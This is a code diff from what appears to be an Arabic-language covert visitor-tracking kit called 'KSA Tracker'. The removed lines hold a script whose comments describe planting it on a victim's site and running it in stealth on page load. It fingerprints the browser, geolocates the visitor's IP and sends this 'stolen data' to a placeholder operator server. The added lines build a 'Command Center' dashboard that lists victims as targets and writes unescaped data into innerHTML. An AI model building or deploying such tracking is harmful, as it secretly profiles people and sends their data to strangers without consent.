@@ -1,52 +1,150 @@
-// ==========================================================
-// KSA TRACKER - CLIENT SIDE SCRIPT (يُوضع في موقع الضحية / الزائر)
-// ==========================================================
-
-(function() {
-    async function captureAndSend() {
-        try {
-            // جمع معلومات النظام والمتصفح والشبكة
-            const visitorData = {
-                userAgent: navigator.userAgent,
-                language: navigator.language,
-                platform: navigator.platform,
-                screenResolution: `${window.screen.width}x${window.screen.height}`,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                cookiesEnabled: navigator.cookieEnabled,
-                hardwareConcurrency: navigator.hardwareConcurrency || 'Unknown',
-                deviceMemory: navigator.deviceMemory || 'Unknown',
-                referrer: document.referrer || 'Direct Entry',
-                currentURL: window.location.href
-            };
-
-            // محاولة جلب عنوان الـ IP والبيانات الجغرافية عبر خدمة خارجية مجانية
-            try {
-                const ipResponse = await fetch('https://ipapi.co/json/');
-                const ipData = await ipResponse.json();
-                visitorData.ip = ipData.ip || 'Unknown';
-                visitorData.city = ipData.city || 'Unknown';
-                visitorData.region = ipData.region || 'Unknown';
-                visitorData.country = ipData.country_name || 'Unknown';
-                visitorData.org = ipData.org || 'Unknown';
-            } catch (e) {
-                visitorData.ip = 'Failed to fetch IP';
-            }
-
-            // إرسال البيانات المسروقة إلى سيرفرك الخاص (قم بتغيير الرابط أدناه لرابط سيرفرك)
-            await fetch('https://YOUR-SERVER-DOMAIN.com/collect', {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(visitorData)
-            });
-
-        } catch (err) {
-            console.error('KSA Tracker Error:', err);
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KSA - Command Center</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', Courier, monospace;
         }
-    }
+        body {
+            background-color: #0b0f19;
+            color: #00ff66;
+            padding: 20px;
+        }
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 2px solid #00ff66;
+            padding-bottom: 15px;
+            margin-bottom: 20px;
+        }
+        h1 {
+            font-size: 24px;
+            letter-spacing: 2px;
+            text-shadow: 0 0 10px rgba(0, 255, 102, 0.5);
+        }
+        .status {
+            background: #111827;
+            border: 1px solid #00ff66;
+            padding: 5px 15px;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 20px;
+            margin-bottom: 20px;
+        }
+        .card {
+            background: #111827;
+            border: 1px solid #1f2937;
+            border-radius: 6px;
+            padding: 20px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+        }
+        .card h3 {
+            color: #9ca3af;
+            font-size: 14px;
+            margin-bottom: 10px;
+        }
+        .card .value {
+            font-size: 22px;
+            font-weight: bold;
+            color: #ffffff;
+        }
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            background: #111827;
+            border-radius: 6px;
+            overflow: hidden;
+            border: 1px solid #1f2937;
+        }
+        th, td {
+            padding: 12px 15px;
+            text-align: right;
+            border-bottom: 1px solid #1f2937;
+            font-size: 14px;
+        }
+        th {
+            background: #1f2937;
+            color: #00ff66;
+        }
+        tr:hover {
+            background: #1a2234;
+        }
+    </style>
+</head>
+<body>
 
-    // تنفيذ السكربت فور تحميل الصفحة بخفاء تام
-    window.addEventListener('load', captureAndSend);
-})();
+    <header>
+        <h1>[ KSA COMMAND CENTER ]</h1>
+        <div class="status">● النظام متصل وجاهز</div>
+    </header>
 
+    <div class="grid">
+        <div class="card">
+            <h3>إجمالي الأهداف المسجلة</h3>
+            <div class="value" id="total-targets">1</div>
+        </div>
+        <div class="card">
+            <h3>المنصة الأكثر رصداً</h3>
+            <div class="value">Windows / Chrome</div>
+        </div>
+        <div class="card">
+            <h3>حالة السيرفر</h3>
+            <div class="value" style="color: #00ff66;">نشط (Active)</div>
+        </div>
+    </div>
+
+    <table>
+        <thead>
+            <tr>
+                <th>التوقيت</th>
+                <th>عنوان الـ IP</th>
+                <th>الدولة / المدينة</th>
+                <th>النظام الأساسي</th>
+                <th>المتصفح</th>
+            </tr>
+        </thead>
+        <tbody id="targets-table">
+            <tr>
+                <td>2026-08-16 07:10:22</td>
+                <td>192.168.1.105</td>
+                <td>المملكة العربية السعودية / الرياض</td>
+                <td>Win32</td>
+                <td>Google Chrome</td>
+            </tr>
+        </tbody>
+    </table>
+
+    <script>
+        // محاكاة استقبال بيانات جديدة وعرضها لحظياً على الواجهة
+        function appendTarget(data) {
+            const tbody = document.getElementById('targets-table');
+            const row = document.createElement('tr');
+            
+            row.innerHTML = `
+                <td>${new Date().toISOString().replace('T', ' ').substring(0, 19)}</td>
+                <td>${data.ip || '127.0.0.1'}</td>
+                <td>${data.country || 'Local'} / ${data.city || 'Local'}</td>
+                <td>${data.platform || 'Unknown'}</td>
+                <td>${data.userAgent.includes('Chrome') ? 'Google Chrome' : 'Other'}</td>
+            `;
+            
+            tbody.prepend(row);
+            
+            let total = document.getElementById('total-targets');
+            total.innerText = parseInt(total.innerText) + 1;
+        }
+    </script>
+
+</body>
+</html>
